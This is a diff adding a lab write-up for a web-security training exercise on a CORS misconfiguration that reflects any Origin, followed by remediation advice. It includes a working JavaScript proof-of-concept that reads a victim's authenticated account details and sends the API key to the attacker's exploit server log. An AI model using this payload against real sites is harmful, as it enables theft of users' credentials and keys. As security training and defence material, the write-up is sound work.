@@ -1,0 +1,82 @@
+# 01 - CORS Vulnerability with Basic Origin Reflection
+
+**Lab:** CORS vulnerability with basic origin reflection
+**Difficulty:** Apprentice
+**Category:** CORS
+
+## Problem
+
+The target application implements CORS but trusts all origins. The
+`/accountDetails` endpoint returns sensitive data (including the
+user's API key) and responds to cross-origin requests with
+credentials allowed, because it reflects whatever `Origin` header
+the client sends back in `Access-Control-Allow-Origin`, paired with
+`Access-Control-Allow-Credentials: true`.
+
+Goal: exploit this misconfiguration to steal the administrator's
+API key.
+
+## Discovery / Exploitation
+
+1. Logged in as `wiener:peter` and visited the account page. Burp's
+   HTTP history showed an AJAX `GET` request to `/accountDetails`
+   that returns the user's API key in the response body, and the
+   response carries `Access-Control-Allow-Credentials: true`.
+2. Sent the request to Repeater and added a test header:
+   ```
+   Origin: https://example.com
+   ```
+3. The response reflected it back:
+   ```
+   Access-Control-Allow-Origin: https://example.com
+   Access-Control-Allow-Credentials: true
+   ```
+   This confirms the server reflects *any* origin rather than
+   checking it against an allowlist — so any website can read this
+   endpoint's response if it's loaded in a victim's authenticated
+   browser.
+
+## Proof of Concept
+
+Hosted on the exploit server (`/exploit`):
+
+```html
+<script>
+    var req = new XMLHttpRequest();
+    req.onload = reqListener;
+    req.open('get','https://YOUR-LAB-ID.web-security-academy.net/accountDetails',true);
+    req.withCredentials = true;
+    req.send();
+
+    function reqListener() {
+        location='/log?key='+this.responseText;
+    };
+</script>
+```
+
+How it works:
+- `withCredentials = true` makes the browser attach the victim's
+  session cookie to the cross-origin request.
+- Because the server reflects the attacker's origin and allows
+  credentials, the browser permits the script to read the response
+  body — which contains the API key.
+- `location='/log?key='+this.responseText` navigates the victim's
+  browser to a URL on the exploit server with the stolen key in the
+  query string, so it lands in the exploit server's access log.
+
+Delivered via **Deliver exploit to victim**, then retrieved the key
+from **Access log** on the exploit server and submitted it to solve
+the lab.
+
+## Remediation
+
+- Do not reflect the `Origin` header into `Access-Control-Allow-Origin`
+  dynamically. Validate it against a strict allowlist of trusted
+  origins.
+- Avoid combining `Access-Control-Allow-Credentials: true` with a
+  wildcard or reflected origin — these two should never be paired
+  without a real allowlist check.
+- Treat `Access-Control-Allow-Origin` reflection as a strong signal
+  during testing: if changing `Origin` to an arbitrary value gets
+  echoed back, the app is vulnerable regardless of what the rest of
+  the CORS config looks like.
